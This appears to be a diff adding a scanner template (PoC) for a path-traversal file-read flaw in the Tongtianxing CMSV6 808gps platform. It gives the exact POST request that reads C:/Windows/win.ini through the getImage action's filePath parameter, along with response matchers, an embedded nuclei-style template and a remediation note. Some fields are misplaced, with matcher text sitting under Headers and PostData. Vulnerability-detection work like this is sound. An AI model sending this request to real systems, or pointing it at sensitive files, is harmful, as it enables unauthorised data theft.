@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-0126'
+Name: '通天星-CMSV6-808gps-文件读取_tongtianxing-CMSV6-808gps-Readfile'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/808gps/StandardReportMediaAction_getImage.action?filePath=C://Windows//win.ini&fileOffset=1&fileSize=100'
+    Headers: |-
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,"[fonts]")
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通天星-CMSV6-808gps-文件读取_tongtianxing-CMSV6-808gps-Readfile
+
+  id: tongtianxing-CMSV6-808gps-Readfile
+
+  info:
+  name: tongtianxing-CMSV6-808gps-Readfile
+  author: HackTwo
+  severity: high
+
+  description: |
+  漏洞测试-Read
+  reference:
+  - https://127.0.0.1
+  tags: auto
+
+  http:
+  - raw:
+  - |
+  POST /808gps/StandardReportMediaAction_getImage.action?filePath=C://Windows//win.ini&fileOffset=1&fileSize=100 HTTP/1.1
+  Host: {{Hostname}}
+  Cache-Control: max-age=0
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate, br
+
+  matchers:
+  - type: dsl
+  dsl:
+  - status_code==200 && contains_all(body,"[fonts]")
+
+
+
+
+  通天星-CMSV6-808gps-文件读取.yaml
+  【判定依据】响应体出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-2936）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://127.0.0.1'
+PocType: yaml
+PocNum: 1
+Hash: ""
